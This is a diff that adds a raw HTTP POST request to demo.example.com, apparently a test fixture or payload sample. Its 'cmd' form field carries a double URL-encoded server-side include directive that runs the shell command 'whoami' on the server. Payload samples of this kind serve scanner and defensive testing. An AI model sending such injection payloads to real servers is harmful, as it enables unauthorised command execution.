@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 65
+Connection: close
+
+cmd=%253C%2521--%2B%2523exec%2Bcmd%253D%2522whoami%2522%2B--%253E
